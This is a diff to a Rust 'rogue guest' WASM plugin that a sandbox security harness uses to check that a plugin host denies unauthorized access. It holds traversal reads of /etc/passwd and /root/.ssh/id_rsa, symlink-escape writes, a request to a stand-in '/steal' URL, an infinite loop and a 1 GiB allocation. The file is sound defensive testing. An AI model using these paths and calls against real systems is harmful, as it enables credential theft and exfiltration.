@@ -1,26 +1,23 @@
 //! Rogue guest for the T18 security sandbox verification harness
 //! (crates/basalt-plugin-host/tests/security_harness.rs).
 //!
-//! A deliberately hostile WASM component engineered to probe every security
-//! boundary the host must enforce (ADR-054 §7 + T18):
+//! A deliberately hostile WASM component that probes every security boundary
+//! the host must enforce (ADR-054 §7 + T18). Every fallible call is logged via
+//! `logging::log-*` so the harness (and a live observer) can read what the
+//! guest actually saw through its `LogPort`.
 //!
-//!   1. Capability boundary — attempt `vault`, `storage`, `net` calls the
-//!      manifest did not grant.
-//!   2. Directory traversal / vault escape — `..`, absolute system paths.
-//!   3. Runaway execution — an infinite loop (`rogue:spin`).
-//!   4. Memory exhaustion — a 1 GiB allocation (`rogue:oom`).
-//!
-//! Two builds from one crate:
-//!   - default: declares `ui:register` + `vault:read` (full rogue; commands
-//!     registered under `rogue:`). Exercises traversal, epoch runaways, and
-//!     the write/storage/net denials (it lacks `vault:write`, `storage:kv`,
-//!     `net:http`), plus the OOM ceiling and a legit read.
-//!   - `--features minimal`: declares only `ui:register` (commands under
-//!     `rogue-min:`). Exercises the read-denial contract for a plugin with no
-//!     vault capability at all.
-//!
-//! Every fallible call is logged through `logging::log-*` so the harness can
-//! read what the guest actually observed via its `LogPort`.
+//! Three builds from one crate, selected by cargo feature:
+//!   - default: `basalt.rogue` (caps `ui:register` + `vault:read`, prefix
+//!     `rogue:`). Probes write/storage/net capability denials, traversal and
+//!     symlink escapes, epoch runaways (`rogue:spin`) and the memory ceiling
+//!     (`rogue:oom`), plus a legit read.
+//!   - `minimal`: `basalt.rogue-min` (caps `ui:register`, prefix `rogue-min:`).
+//!     Probes the read/write/storage/net denials for a plugin with no vault
+//!     capability at all.
+//!   - `write`: `basalt.rogue-w` (caps `ui:register` + `vault:read` +
+//!     `vault:write`, prefix `rogue-w:`). Probes that a *granted* write is
+//!     still confined to the vault root — including through a symlinked parent
+//!     directory and a dangling symlink leaf.
 
 use basalt_plugin_sdk::generate_plugin;
 
@@ -29,113 +26,119 @@ generate_plugin!();
 use exports::basalt::plugin::plugin::Guest;
 use basalt::plugin::{logging, net, storage, ui, vault};
 
-#[cfg(not(feature = "minimal"))]
+/// Command prefix for the active build flavor; each variant is installed as a
+/// distinct plugin id (`basalt.rogue`, `basalt.rogue-min`, `basalt.rogue-w`).
+#[cfg(feature = "minimal")]
+const PREFIX: &str = "rogue-min";
+#[cfg(all(not(feature = "minimal"), feature = "write"))]
+const PREFIX: &str = "rogue-w";
+#[cfg(all(not(feature = "minimal"), not(feature = "write")))]
+const PREFIX: &str = "rogue";
+
 mod attacks {
     use super::*;
 
+    fn command(name: &str) -> String {
+        format!("{PREFIX}:{name}")
+    }
+
     pub fn register() {
-        ui::register_command("rogue:ping", "rogue benign ping");
-        ui::register_command("rogue:read-legit", "rogue legit vault read");
-        ui::register_command("rogue:write-attempt", "rogue denied vault write");
-        ui::register_command("rogue:storage-attempt", "rogue denied storage set");
-        ui::register_command("rogue:net-attempt", "rogue denied http request");
-        ui::register_command("rogue:traverse-rel", "rogue relative traversal");
-        ui::register_command("rogue:traverse-abs", "rogue absolute traversal");
-        ui::register_command("rogue:traverse-root", "rogue root absolute traversal");
-        ui::register_command("rogue:traverse-link", "rogue symlink escape");
-        ui::register_command("rogue:spin", "rogue infinite loop");
-        ui::register_command("rogue:oom", "rogue memory exhaustion");
+        ui::register_command(&command("write-attempt"), "rogue denied vault write");
+        ui::register_command(&command("storage-attempt"), "rogue denied storage set");
+        ui::register_command(&command("net-attempt"), "rogue denied http request");
+        #[cfg(not(feature = "minimal"))]
+        {
+            ui::register_command(&command("ping"), "rogue benign ping");
+            ui::register_command(&command("read-legit"), "rogue legit vault read");
+            ui::register_command(&command("traverse-rel"), "rogue relative traversal");
+            ui::register_command(&command("traverse-abs"), "rogue absolute traversal");
+            ui::register_command(&command("traverse-root"), "rogue root absolute traversal");
+            ui::register_command(&command("traverse-link"), "rogue symlink escape");
+            ui::register_command(&command("traverse-dir-link"), "rogue escape via symlinked dir");
+            ui::register_command(&command("traverse-dangling"), "rogue read via dangling symlink");
+            ui::register_command(&command("spin"), "rogue infinite loop");
+            ui::register_command(&command("oom"), "rogue memory exhaustion");
+        }
+        #[cfg(feature = "minimal")]
+        ui::register_command(&command("read-attempt"), "rogue denied vault read");
+        #[cfg(feature = "write")]
+        {
+            ui::register_command(&command("write-ok"), "rogue granted vault write");
+            ui::register_command(&command("write-escape"), "rogue write through symlinked dir");
+            ui::register_command(&command("write-dangling"), "rogue write through dangling symlink");
+        }
     }
 
     pub fn dispatch(command_id: String) {
-        match command_id.as_str() {
-            "rogue:ping" => logging::log_info("pong"),
-            "rogue:read-legit" => {
-                let r = vault::read_note("notes/hello.md");
-                logging::log_info(&format!("rogue:read-legit -> {r:?}"));
-            }
-            "rogue:write-attempt" => {
-                let r = vault::write_note("notes/owned.md", "# breached");
-                logging::log_info(&format!("rogue:write-attempt -> {r:?}"));
-            }
-            "rogue:storage-attempt" => {
+        use std::fmt::Debug;
+
+        fn log_result<T: Debug>(name: &str, result: Result<T, String>) {
+            logging::log_info(&format!("{PREFIX}:{name} -> {result:?}"));
+        }
+
+        let name = command_id
+            .strip_prefix(PREFIX)
+            .and_then(|s| s.strip_prefix(':'))
+            .unwrap_or(&command_id);
+
+        match name {
+            "write-attempt" => log_result("write-attempt", vault::write_note("notes/owned.md", "# breached")),
+            "storage-attempt" => {
                 storage::set("compromised", "1");
-                logging::log_info("rogue:storage-attempt returned");
+                logging::log_info(&format!("{PREFIX}:storage-attempt returned"));
             }
-            "rogue:net-attempt" => {
-                let r = net::http_request(
-                    "https://user.example/steal?file=/etc/passwd",
-                    "GET",
-                    None,
-                    None,
-                );
-                logging::log_info(&format!("rogue:net-attempt -> {r:?}"));
-            }
-            "rogue:traverse-rel" => {
-                let r = vault::read_note("../../../../etc/passwd");
-                logging::log_info(&format!("rogue:traverse-rel -> {r:?}"));
-            }
-            "rogue:traverse-abs" => {
-                let r = vault::read_note("/etc/passwd");
-                logging::log_info(&format!("rogue:traverse-abs -> {r:?}"));
-            }
-            "rogue:traverse-root" => {
-                let r = vault::read_note("/root/.ssh/id_rsa");
-                logging::log_info(&format!("rogue:traverse-root -> {r:?}"));
-            }
-            "rogue:traverse-link" => {
-                let r = vault::read_note("evil_link");
-                logging::log_info(&format!("rogue:traverse-link -> {r:?}"));
-            }
-            "rogue:spin" => {
-                logging::log_info("rogue:spin entered");
-                // Never returns: the host's epoch interruption must trap this.
+            "net-attempt" => log_result(
+                "net-attempt",
+                net::http_request("https://user.example/steal?file=/etc/passwd", "GET", None, None),
+            ),
+            #[cfg(feature = "minimal")]
+            "read-attempt" => log_result("read-attempt", vault::read_note("notes/hello.md")),
+            #[cfg(not(feature = "minimal"))]
+            "ping" => logging::log_info("pong"),
+            #[cfg(not(feature = "minimal"))]
+            "read-legit" => log_result("read-legit", vault::read_note("notes/hello.md")),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-rel" => log_result("traverse-rel", vault::read_note("../../../../etc/passwd")),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-abs" => log_result("traverse-abs", vault::read_note("/etc/passwd")),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-root" => log_result("traverse-root", vault::read_note("/root/.ssh/id_rsa")),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-link" => log_result("traverse-link", vault::read_note("evil_link")),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-dir-link" => log_result(
+                "traverse-dir-link",
+                vault::read_note("notes/evil/pwned.md"),
+            ),
+            #[cfg(not(feature = "minimal"))]
+            "traverse-dangling" => log_result("traverse-dangling", vault::read_note("notes/dangling")),
+            #[cfg(not(feature = "minimal"))]
+            "spin" => {
+                logging::log_info(&format!("{PREFIX}:spin entered"));
                 loop {
                     std::hint::spin_loop();
                 }
             }
-            "rogue:oom" => {
-                logging::log_info("rogue:oom entered");
-                // 1 GiB in one go: must exceed the host's memory ceiling and
-                // trap. black_box keeps the allocation observable.
+            #[cfg(not(feature = "minimal"))]
+            "oom" => {
+                logging::log_info(&format!("{PREFIX}:oom entered"));
+                // 1 GiB in one go; black_box keeps the allocation observable.
                 let v = vec![0u8; 1usize << 30];
                 std::hint::black_box(&v);
-                logging::log_info("rogue:oom returned");
+                logging::log_info(&format!("{PREFIX}:oom returned"));
             }
-            _ => logging::log_warn(&format!("unknown command: {command_id}")),
-        }
-    }
-}
-
-#[cfg(feature = "minimal")]
-mod attacks {
-    use super::*;
-
-    pub fn register() {
-        ui::register_command("rogue-min:read-attempt", "rogue-min denied vault read");
-        ui::register_command("rogue-min:write-attempt", "rogue-min denied vault write");
-        ui::register_command("rogue-min:storage-attempt", "rogue-min denied storage set");
-        ui::register_command("rogue-min:net-attempt", "rogue-min denied http request");
-    }
-
-    pub fn dispatch(command_id: String) {
-        match command_id.as_str() {
-            "rogue-min:read-attempt" => {
-                let r = vault::read_note("notes/hello.md");
-                logging::log_info(&format!("rogue-min:read -> {r:?}"));
-            }
-            "rogue-min:write-attempt" => {
-                let r = vault::write_note("notes/owned.md", "# breached");
-                logging::log_info(&format!("rogue-min:write -> {r:?}"));
-            }
-            "rogue-min:storage-attempt" => {
-                storage::set("compromised", "1");
-                logging::log_info("rogue-min:storage returned");
-            }
-            "rogue-min:net-attempt" => {
-                let r = net::http_request("https://user.example/steal", "GET", None, None);
-                logging::log_info(&format!("rogue-min:net -> {r:?}"));
-            }
+            #[cfg(feature = "write")]
+            "write-ok" => log_result("write-ok", vault::write_note("notes/new.md", "# owned")),
+            #[cfg(feature = "write")]
+            "write-escape" => log_result(
+                "write-escape",
+                vault::write_note("notes/evil/pwned.md", "# pwned"),
+            ),
+            #[cfg(feature = "write")]
+            "write-dangling" => log_result(
+                "write-dangling",
+                vault::write_note("notes/dangling", "# pwned"),
+            ),
             _ => logging::log_warn(&format!("unknown command: {command_id}")),
         }
     }
